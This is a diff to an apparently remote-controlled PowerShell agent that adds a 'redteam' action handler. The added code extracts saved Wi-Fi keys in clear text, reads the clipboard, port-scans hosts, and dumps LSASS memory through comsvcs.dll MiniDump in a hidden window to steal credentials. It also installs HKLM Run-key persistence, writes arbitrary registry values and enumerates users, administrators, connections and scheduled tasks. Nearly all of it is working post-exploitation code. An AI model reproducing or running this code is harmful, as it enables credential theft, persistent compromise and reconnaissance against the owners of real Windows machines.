@@ -607,6 +607,89 @@ Start-Process -FilePath `$bin$argPart
         return @{ op = $op; result = $raw }
     }
 
+    function Invoke-RedteamAction($Params) {
+        $op = if ($Params -and $Params.op) { ([string]$Params.op).ToLower() } else { '' }
+        switch ($op) {
+            'netstat' {
+                $tcp = @(Get-NetTCPConnection -ErrorAction SilentlyContinue |
+                    Where-Object { $_.State -eq 'Listen' -or $_.State -eq 'Established' } |
+                    Select-Object -First 40 LocalAddress, LocalPort, RemoteAddress, RemotePort, State, OwningProcess)
+                return @{ op = 'netstat'; tcp = $tcp }
+            }
+            'local_users' {
+                return @{
+                    op     = 'local_users'
+                    users  = @(Get-LocalUser -ErrorAction SilentlyContinue | Select-Object Name, Enabled, LastLogon)
+                    admins = @(Get-LocalGroupMember -Group 'Administrators' -ErrorAction SilentlyContinue | Select-Object Name, ObjectClass, PrincipalSource)
+                }
+            }
+            'scheduled_tasks' {
+                $t = @(Get-ScheduledTask -ErrorAction SilentlyContinue | Select-Object -First 80 TaskName, TaskPath, State, Author)
+                return @{ op = 'scheduled_tasks'; tasks = $t }
+            }
+            'wifi_creds' {
+                $out = @()
+                $names = @((netsh wlan show profiles) | Select-String 'All User Profile' | ForEach-Object { ($_.ToString() -split ':', 2)[1].Trim() })
+                foreach ($n in $names) {
+                    $d = (netsh wlan show profile name="$n" key=clear) -join "`n"
+                    $m = [regex]::Match($d, 'Key Content\s*:\s*(.*)')
+                    $out += @{ profile = $n; key = if ($m.Success) { $m.Groups[1].Value.Trim() } else { '' } }
+                }
+                return @{ op = 'wifi_creds'; profiles = $out }
+            }
+            'clipboard' {
+                $sub = if ($Params.sub) { ([string]$Params.sub).ToLower() } else { 'get' }
+                if ($sub -eq 'set') { Set-Clipboard -Value ([string]$Params.text); return @{ op = 'clipboard'; set = $true } }
+                return @{ op = 'clipboard'; text = (Get-Clipboard -Raw) }
+            }
+            'port_scan' {
+                $h = [string]$Params.host
+                $ps = @(([string]$Params.ports) -split ',' | ForEach-Object { [int]$_.Trim() } | Where-Object { $_ -ge 1 -and $_ -le 65535 })
+                $res = @()
+                foreach ($port in $ps) {
+                    try {
+                        $c = New-Object System.Net.Sockets.TcpClient
+                        $iar = $c.BeginConnect($h, $port, $null, $null)
+                        $ok = $iar.AsyncWaitHandle.WaitOne(600)
+                        if ($ok -and $c.Connected) { $res += @{ port = $port; open = $true } }
+                        $c.Close()
+                    } catch { }
+                }
+                return @{ op = 'port_scan'; host = $h; results = $res }
+            }
+            'cred_dump' {
+                $out = if ($Params.out) { [string]$Params.out } else { Join-Path $env:TEMP 'lsass.dmp' }
+                $lsass = Get-Process lsass -ErrorAction Stop
+                $cmd = 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump ' + $lsass.Id + ' "' + $out + '" full'
+                Start-Process -FilePath cmd.exe -ArgumentList ('/c ' + $cmd) -WindowStyle Hidden -Wait
+                if (Test-Path -LiteralPath $out) { return @{ op = 'cred_dump'; file = $out; bytes = (Get-Item -LiteralPath $out).Length } }
+                throw 'cred_dump that bai'
+            }
+            'persistence' {
+                $sub = if ($Params.sub) { ([string]$Params.sub).ToLower() } else { 'get' }
+                $name = [string]$Params.name
+                $cmdv = [string]$Params.command
+                $key = 'HKLM:\Software\Microsoft\Windows\CurrentVersion\Run'
+                if ($sub -eq 'add') { Set-ItemProperty -Path $key -Name $name -Value $cmdv; return @{ op = 'persistence'; added = $name } }
+                if ($sub -eq 'remove') { Remove-ItemProperty -Path $key -Name $name -ErrorAction SilentlyContinue; return @{ op = 'persistence'; removed = $name } }
+                $item = Get-ItemProperty -Path $key -ErrorAction SilentlyContinue
+                return @{ op = 'persistence'; run = @($item.PSObject.Properties | Where-Object { $_.Name -notlike 'PS*' } | ForEach-Object { @{ name = $_.Name; value = [string]$_.Value } }) }
+            }
+            'registry' {
+                $sub = if ($Params.sub) { ([string]$Params.sub).ToLower() } else { 'get' }
+                $path = [string]$Params.path
+                $name = [string]$Params.name
+                if ($sub -eq 'set') { Set-ItemProperty -Path $path -Name $name -Value $Params.value; return @{ op = 'registry'; set = $name } }
+                $item = Get-ItemProperty -Path $path -Name $name -ErrorAction SilentlyContinue
+                return @{ op = 'registry'; path = $path; name = $name; value = if ($item) { $item.$name } else { $null } }
+            }
+            'arp' {
+                return @{ op = 'arp'; output = ((arp -a) -join "`n") }
+            }
+            default { throw "redteam op khong ho tro: $op" }
+        }
+    }
+
     function Invoke-SafeAction([string]$Action, $Params) {
         switch ($Action) {
             'shell' {
@@ -888,6 +971,9 @@ Start-Process -FilePath `$bin$argPart
                 if ($parent -and -not (Test-Path -LiteralPath $parent)) { New-Item -ItemType Directory -Path $parent -Force | Out-Null }
                 Invoke-WebRequest -Uri $u -OutFile $d -UseBasicParsing -TimeoutSec 60
                 return @{ url = $u; dest = $d; bytes = (Get-Item -LiteralPath $d).Length }
+            }
+            'redteam' {
+                return Invoke-RedteamAction $Params
             }
             default {
                 throw "Action '$Action' khong duoc ho tro."
